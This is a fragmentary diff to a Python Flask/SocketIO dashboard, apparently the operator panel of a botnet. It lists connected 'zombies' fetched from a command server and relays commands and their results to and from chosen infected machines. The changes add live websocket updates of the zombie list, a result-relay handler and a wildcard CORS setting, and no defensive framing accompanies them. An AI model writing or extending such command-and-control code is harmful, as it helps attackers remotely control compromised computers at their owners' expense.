@@ -5,19 +5,17 @@ import threading
 import time
 
 app = Flask(__name__)
-socketio = SocketIO(app)
+socketio = SocketIO(app, cors_allowed_origins="*")
 SERVER_URL = "http://172.20.10.2:8000"
 
 # Dictionary to store zombie information
 zombies = {}
 zombies_lock = threading.Lock()  # Lock to handle concurrency
 
-
 @app.route('/')
 def dashboard():
     with zombies_lock:
         return render_template('dashboard.html', zombies=zombies, time=time)
-
 
 @app.route('/command', methods=['POST'])
 def send_command():
@@ -45,7 +43,6 @@ def send_command():
 
     return jsonify({"responses": responses})
 
-
 @socketio.on('send_command')
 def handle_send_command(data):
     zombie_ids = data.get("zombie_ids", [])
@@ -71,16 +68,16 @@ def handle_send_command(data):
 
     emit('command_response', responses)
 
-
 @socketio.on('connect')
 def handle_connect():
     print("WebSocket client connected")
-
+    # Lorsqu'un client se connecte, envoyer immédiatement la liste actuelle des zombies
+    with zombies_lock:
+        socketio.emit('update_zombies', zombies)
 
 @socketio.on('disconnect')
 def handle_disconnect():
     print("WebSocket client disconnected")
-
 
 # Function to refresh zombies list periodically
 def refresh_zombies():
@@ -94,6 +91,7 @@ def refresh_zombies():
                         zombies.clear()
                         zombies.update(new_zombies)
                     print("Zombies connectés:", zombies)
+                    socketio.emit('update_zombies', new_zombies)  # Émettre les mises à jour des zombies à tous les clients connectés
                 else:
                     print("Données de zombies au format inattendu")
             else:
@@ -102,6 +100,12 @@ def refresh_zombies():
             print("Erreur de connexion au serveur")
         time.sleep(10)
 
+@socketio.on('update_result')
+def handle_update_result(data):
+    # Envoyer le résultat de la commande reçue au client
+    socketio.emit('command_response', {
+        data['zombie_id']: data['result']
+    })
 
 if __name__ == "__main__":
     threading.Thread(target=refresh_zombies, daemon=True).start()
